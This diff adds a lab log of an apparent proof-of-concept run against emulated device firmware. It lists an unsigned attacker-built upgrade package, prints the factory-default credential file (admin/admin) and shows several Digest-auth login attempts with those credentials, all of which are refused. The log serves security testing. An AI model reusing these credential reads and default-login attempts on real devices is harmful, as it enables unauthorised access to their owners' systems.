@@ -1,0 +1,389 @@
+
+===== B05-08 PoC run =====
+host date: 2026-12-29 05:27:28 +0800
+kernel: vmlinuz-6.1.0-50-armmp (Debian armmp 6.1.0-50-armmp), qemu-system-arm virt, cortex-a15, TCG
+initramfs sha256: 0f7498e5b5394928062999ae5262a211da91d9164f7691aaae72948bc50ce042
+
+===== attacker-built package (no vendor signature, no key; built by emu_poc.py) =====
+V60SS_F63.HI_V9.1.44_poc.img: 984 bytes, md5 60c6b8996215e3ec8967d556b125f6e4
+  dev/MBOOT                        48 bytes
+  dev/RECOVER                      60 bytes
+  dev/rootfs-recovery.img_s        48 bytes
+  dev/compatible_version_flag       0 bytes
+  userdata/upgrade.img             38 bytes
+  etc/poc_marker_B05-08            86 bytes
+
+===== guest web server ready after 38.6s (vendor lighttpd, 127.0.0.1:38341 -> guest 192.168.100.88:80) =====
+
+===== guest> vendor processes =====
+# guest> ps | grep -E 'lighttpd|upgrade' | grep -v grep
+cho LAB-READY
+echo LAB-READY
+echo LAB-READY
+echo LAB-READY
+cho LAB-READY
+/bin/sh: cho: not found
+/ #
+echo LAB-READY
+LAB-READY
+/ #
+echo LAB-READY
+LAB-READY
+/ #
+echo LAB-READY
+LAB-READY
+412 root       0:00 ./upgrade ARM_NO_EXIST
+441 root       0:00 ./lighttpd -f ../config/lighttpd.conf
+/ #
+
+===== guest> factory-default credential file (lighttpd digest auth + TCP 5555 daemon) =====
+# guest> cat /data/passwd.conf 2>&1 | grep -v '^$'
+username = "admin"
+userpasswd = "admin"
+guestlock = "1"
+guestname = "guest"
+guestpasswd = "guest"
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> export LD_LIBRARY_PATH=/config/lib:/customer/lib:/data_ext
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> kill -9 $(cat /customer/lighttpd/state/lighttpd.pid)
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> sleep 1; netstat -lnt | grep ':80 ' || echo PORT80-FREE
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf &
+cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf
+&
+[2022-07-31 20:00:52.23] System started
+2022-07-31 20:00:52: (network.c.362) can't bind to socket: 0.0.0.0:80: Address already in use
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /; sleep 3; netstat -lnt | grep ':80 '
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== [1] GET without credentials is refused =====
+$ GET /cgi-bin/param.cgi?action=list
+<-- 401
+HTTP/1.1 401 Unauthorized
+WWW-Authenticate: Digest realm="ignored-for-authn-tkt", charset="UTF-8", algorithm="SHA-256", nonce="4c:e700ecbea3a3391f4cb05226a9840881a02f5877e9e55263b1989770107466bb", qop="auth"
+Content-Type: text/html
+Content-Length: 347
+Date: Mon, 01 Aug 2022 00:00:58 GMT
+Server: lighttpd/1.4.56-devel-lighttpd-1.4.55-341-gd2d5f2
+--- body ---
+<?xml version="1.0" encoding="iso-8859-1"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN"
+         "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" lang="en">
+ <head>
+  <title>401 Unauthorized</title>
+ </head>
+ <body>
+  <h1>401 Unauthorized</h1>
+ </body>
+</html>
+
+===== [2] Digest admin:admin - variant std_noquery =====
+$ GET /cgi-bin/param.cgi
+<-- 401
+HTTP/1.1 401 Unauthorized
+WWW-Authenticate: Digest realm="ignored-for-authn-tkt", charset="UTF-8", algorithm="SHA-256", nonce="4c:8bb81d3fc3b61960676481b07101cee4e0ea5b203ab6768a0b945a212dfc16fb", qop="auth"
+Content-Type: text/html
+Content-Length: 347
+Date: Mon, 01 Aug 2022 00:00:59 GMT
+Server: lighttpd/1.4.56-devel-lighttpd-1.4.55-341-gd2d5f2
+--- Authorization sent ---
+Digest username="admin", realm="ignored-for-authn-tkt", nonce="4c:c51d58e5e96350181f1819e5eaf86d126027c5cf0c644d579b21d143187432ff", uri="/cgi-bin/param.cgi", algorithm=SHA-256, response="86fe3bd5f1f391b5536f182078311209dee84ecc5d5d6147272d02a6cc8883b5", qop=auth, nc=00000001, cnonce="4aa39a855415cd
+--- body ---
+<?xml version="1.0" encoding="iso-8859-1"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN"
+         "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" lang="en">
+ <head>
+... (347 bytes total)
+
+===== guest> vendor lighttpd error log =====
+# guest> tail -n 2 /dev/light.err
+tail: can't open '/dev/light.err': No such file or directory
+tail: no files
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> export LD_LIBRARY_PATH=/config/lib:/customer/lib:/data_ext
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> kill -9 $(cat /customer/lighttpd/state/lighttpd.pid)
+cat: can't open '/customer/lighttpd/state/lighttpd.pid': No such file or directory
+sh: you need to specify whom to kill
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> sleep 1; netstat -lnt | grep ':80 ' || echo PORT80-FREE
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf &
+cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf
+&
+[2022-07-31 20:01:18.59] System started
+echo "@@E1""2ND2022-07-31 20:01:18: (network.c.362) can't bind to socket: 0.0.0.0:80: Address already in use
+@@"
+[1]+  Done(255)                  cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /; sleep 3; netstat -lnt | grep ':80 '
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== [3] Digest admin:admin - variant std_tkt_ha1 =====
+$ GET /cgi-bin/param.cgi
+<-- 401
+HTTP/1.1 401 Unauthorized
+WWW-Authenticate: Digest realm="ignored-for-authn-tkt", charset="UTF-8", algorithm="SHA-256", nonce="66:70a5460a6225f6611555349527d88286e49361f9f60858370071069c57fde7af", qop="auth"
+Content-Type: text/html
+Content-Length: 347
+Connection: close
+Date: Mon, 01 Aug 2022 00:01:25 GMT
+Server: lighttpd/1.4.56-devel-lighttpd-1.4.55-341-gd2d5f2
+--- Authorization sent ---
+Digest username="admin", realm="ignored-for-authn-tkt", nonce="66:b88c4b5368e818f8150b329663a83699f9f97a9a30c399ee43ca086dc9ca6c72", uri="/cgi-bin/param.cgi", algorithm=SHA-256, response="ea2308160aaba68b447307e7bccc3ed35d644dd12ebcfdf94dda2da528d0a63d", qop=auth, nc=00000001, cnonce="55700ee0936d39
+--- body ---
+<?xml version="1.0" encoding="iso-8859-1"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN"
+         "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" lang="en">
+ <head>
+... (347 bytes total)
+
+===== guest> vendor lighttpd error log =====
+# guest> tail -n 2 /dev/light.err
+tail: can't open '/dev/light.err': No such file or directory
+tail: no files
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> export LD_LIBRARY_PATH=/config/lib:/customer/lib:/data_ext
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> kill -9 $(cat /customer/lighttpd/state/lighttpd.pid)
+cat: can't open '/customer/lighttpd/state/lighttpd.pid': No such file or directory
+sh: you need to specify whom to kill
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> sleep 1; netstat -lnt | grep ':80 ' || echo PORT80-FREE
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf &
+cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf
+&
+[2022-07-31 20:01:44.89] System started
+2022-07-31 20:01:44: (network.c.362) can't bind to socket: 0.0.0.0:80: Address already in use
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /; sleep 3; netstat -lnt | grep ':80 '
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== [4] Digest admin:admin - variant std_uri_login =====
+$ GET /cgi-bin/param.cgi
+<-- 400
+HTTP/1.1 400 Bad Request
+Content-Type: text/html
+Content-Length: 345
+Date: Mon, 01 Aug 2022 00:01:52 GMT
+Server: lighttpd/1.4.56-devel-lighttpd-1.4.55-341-gd2d5f2
+--- Authorization sent ---
+Digest username="admin", realm="ignored-for-authn-tkt", nonce="80:dce3185ab8821deb38d6d9c315461afcfeb5f4b14a7299ffb19de488f533e78c", uri="/login", algorithm=SHA-256, response="090fd0c81f112d2f1656037f985dbfbc3a8938d82a2ac5b5b05eb5ac384314f7", qop=auth, nc=00000001, cnonce="9db7b98f843da5e9"
+--- body ---
+<?xml version="1.0" encoding="iso-8859-1"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN"
+         "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" lang="en">
+ <head>
+... (345 bytes total)
+
+===== guest> vendor lighttpd error log =====
+# guest> tail -n 2 /dev/light.err
+tail: can't open '/dev/light.err': No such file or directory
+tail: no files
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> export LD_LIBRARY_PATH=/config/lib:/customer/lib:/data_ext
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> kill -9 $(cat /customer/lighttpd/state/lighttpd.pid)
+cat: can't open '/customer/lighttpd/state/lighttpd.pid': No such file or directory
+sh: you need to specify whom to kill
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> sleep 1; netstat -lnt | grep ':80 ' || echo PORT80-FREE
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf &
+cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf
+&
+[2022-07-31 20:02:11.39] System started
+2022-07-31 20:02:11: (network.c.362) can't bind to socket: 0.0.0.0:80: Address already in use
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /; sleep 3; netstat -lnt | grep ':80 '
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== [5] Digest admin:admin - variant std_md5_ha1 =====
+$ GET /cgi-bin/param.cgi
+<-- 401
+HTTP/1.1 401 Unauthorized
+WWW-Authenticate: Digest realm="ignored-for-authn-tkt", charset="UTF-8", algorithm="SHA-256", nonce="9b:84c7b462423d2e9c6e4090cce1f74fba476a47ab64a8d760ffae3ad5012ede66", qop="auth"
+Content-Type: text/html
+Content-Length: 347
+Connection: close
+Date: Mon, 01 Aug 2022 00:02:18 GMT
+Server: lighttpd/1.4.56-devel-lighttpd-1.4.55-341-gd2d5f2
+--- Authorization sent ---
+Digest username="admin", realm="ignored-for-authn-tkt", nonce="9b:802d279d7b53ee947ffe7ba5033e2da5f4bba97afdf0c3d63d6b18e81cff8e48", uri="/cgi-bin/param.cgi", algorithm=SHA-256, response="e52ec43043e015bb8f113d4be1fdae216261fbc8c064ea5ae97fb64132d850a8", qop=auth, nc=00000001, cnonce="eadac17be8f344
+--- body ---
+<?xml version="1.0" encoding="iso-8859-1"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN"
+         "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" lang="en">
+ <head>
+... (347 bytes total)
+
+===== guest> vendor lighttpd error log =====
+# guest> tail -n 2 /dev/light.err
+tail: can't open '/dev/light.err': No such file or directory
+tail: no files
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> export LD_LIBRARY_PATH=/config/lib:/customer/lib:/data_ext
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> kill -9 $(cat /customer/lighttpd/state/lighttpd.pid)
+cat: can't open '/customer/lighttpd/state/lighttpd.pid': No such file or directory
+sh: you need to specify whom to kill
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> sleep 1; netstat -lnt | grep ':80 ' || echo PORT80-FREE
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf &
+cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf
+&
+[2022-07-31 20:02:37.82] System started
+2022-07-31 20:02:37: (network.c.362) can't bind to socket: 0.0.0.0:80: Address already in use
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /; sleep 3; netstat -lnt | grep ':80 '
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== [6] Digest admin:admin - variant std_ha1_is_pw =====
+$ GET /cgi-bin/param.cgi
+<-- 401
+HTTP/1.1 401 Unauthorized
+WWW-Authenticate: Digest realm="ignored-for-authn-tkt", charset="UTF-8", algorithm="SHA-256", nonce="b5:260335a051cc638d60bfcfbbfb288bb4cf0d1edc3d3c87adf767ec8f600edebe", qop="auth"
+Content-Type: text/html
+Content-Length: 347
+Connection: close
+Date: Mon, 01 Aug 2022 00:02:45 GMT
+Server: lighttpd/1.4.56-devel-lighttpd-1.4.55-341-gd2d5f2
+--- Authorization sent ---
+Digest username="admin", realm="ignored-for-authn-tkt", nonce="b5:e75bf30e25ebdf48c8fda56efb7b2a6fbd0a5eb1f60db6742d12c494cb1a14ef", uri="/cgi-bin/param.cgi", algorithm=SHA-256, response="ca82e12d8880272258682588268a9cc024d0c5e400fd0a2474488f0c2189ca94", qop=auth, nc=00000001, cnonce="fb79bfc84ca264
+--- body ---
+<?xml version="1.0" encoding="iso-8859-1"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN"
+         "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" lang="en">
+ <head>
+... (347 bytes total)
+
+===== guest> vendor lighttpd error log =====
+# guest> tail -n 2 /dev/light.err
+tail: can't open '/dev/light.err': No such file or directory
+tail: no files
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> export LD_LIBRARY_PATH=/config/lib:/customer/lib:/data_ext
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> kill -9 $(cat /customer/lighttpd/state/lighttpd.pid)
+cat: can't open '/customer/lighttpd/state/lighttpd.pid': No such file or directory
+sh: you need to specify whom to kill
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> sleep 1; netstat -lnt | grep ':80 ' || echo PORT80-FREE
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf &
+cd /customer/lighttpd/sbin && ./lighttpd -D -f ../config/lighttpd.diag.conf
+&
+[2022-07-31 20:03:04.07] System started
+2022-07-31 20:03:04: (network.c.362) can't bind to socket: 0.0.0.0:80: Address already in use
+
+===== guest> LAB STEP (diagnostic): restart lighttpd with a copy of its config in which only server.errorlog is set =====
+# guest> cd /; sleep 3; netstat -lnt | grep ':80 '
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN
+/ #
+
+===== [7] Digest admin:admin - variant std_realm_empty =====
+$ GET /cgi-bin/param.cgi
+<-- 401
+HTTP/1.1 401 Unauthorized
+WWW-Authenticate: Digest realm="ignored-for-authn-tkt", charset="UTF-8", algorithm="SHA-256", nonce="cf:05846440a7d7b6dfbfb0129312ce485f115000519ad0d4ac7bd4fa5117d0f58c", qop="auth"
+Content-Type: text/html
+Content-Length: 347
+Connection: close
+Date: Mon, 01 Aug 2022 00:03:11 GMT
+Server: lighttpd/1.4.56-devel-lighttpd-1.4.55-341-gd2d5f2
+--- Authorization sent ---
+Digest username="admin", realm="ignored-for-authn-tkt", nonce="cf:10990ca9abcc8bcf3ce405bb621b363d20ddfff6a09a8ca145eb17e0f210024d", uri="/cgi-bin/param.cgi", algorithm=SHA-256, response="e032cf8ae4046ee3e6976c3953f360f9450fb7b5e73a3f7d3a2b61a79c3726f2", qop=auth, nc=00000001, cnonce="efaa5e1de6bd11
+--- body ---
+<?xml version="1.0" encoding="iso-8859-1"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN"
+         "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" lang="en">
+ <head>
+... (347 bytes total)
+
+===== guest> vendor lighttpd error log =====
+# guest> tail -n 2 /dev/light.err
+tail: can't open '/dev/light.err': No such file or directory
+tail: no files
+/ #
+
+===== VM shut down =====
+qemu exit code 0
+remaining B05-08-poc VMs: none
